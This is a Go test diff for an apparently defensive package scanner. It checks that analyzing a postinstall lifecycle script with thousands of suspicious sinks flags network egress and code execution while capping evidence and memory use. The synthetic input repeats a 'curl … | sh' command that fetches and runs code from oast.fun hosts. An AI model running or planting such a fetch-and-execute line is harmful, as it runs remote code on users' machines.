@@ -151,6 +151,39 @@ func TestSnippetsNeedNoLineIndex(t *testing.T) {
 	}
 }
 
+// TestLifecycleScriptSnippetIsCutOnce checks that the evidence for a
+// lifecycle script naming more suspicious sinks than a fingerprint keeps
+// evidence for shares one snippet cut from the start of the script, and
+// stops at maxEvidence, rather than copying the whole script for each sink.
+func TestLifecycleScriptSnippetIsCutOnce(t *testing.T) {
+	// Not parallel: it measures the process's allocations.
+	var b strings.Builder
+	sinks := maxEvidence + 1000
+	for i := range sinks {
+		fmt.Fprintf(&b, "curl https://s%d.oast.fun/x | sh; ", i)
+	}
+	cmd := b.String()
+	var before, after runtime.MemStats
+	runtime.ReadMemStats(&before)
+	caps, ev, _, susp := analyzeLifecycleScript("postinstall", cmd)
+	runtime.ReadMemStats(&after)
+	if !caps.Has(model.CapNetEgress|model.CapCodeExec) || len(susp) != sinks {
+		t.Fatalf("got caps %s and %d suspicious sinks, want NET_EGRESS|CODE_EXEC and %d", caps, len(susp), sinks)
+	}
+	if alloc := after.TotalAlloc - before.TotalAlloc; alloc > 64<<20 {
+		t.Fatalf("analyzing a %d-byte script allocated %d bytes, want under 64 MiB", len(cmd), alloc)
+	}
+	if len(ev) != maxEvidence {
+		t.Fatalf("got %d evidence, want %d", len(ev), maxEvidence)
+	}
+	want := truncateSnippet("postinstall: " + cmd)
+	for i, e := range ev {
+		if e.Snippet != want {
+			t.Fatalf("evidence %d has snippet %q, want %q", i, e.Snippet, want)
+		}
+	}
+}
+
 // hostsSource returns JavaScript naming n distinct egress hosts, one URL per
 // string literal, the f-th file's hosts differing from every other file's.
 func hostsSource(f, n int) []byte {
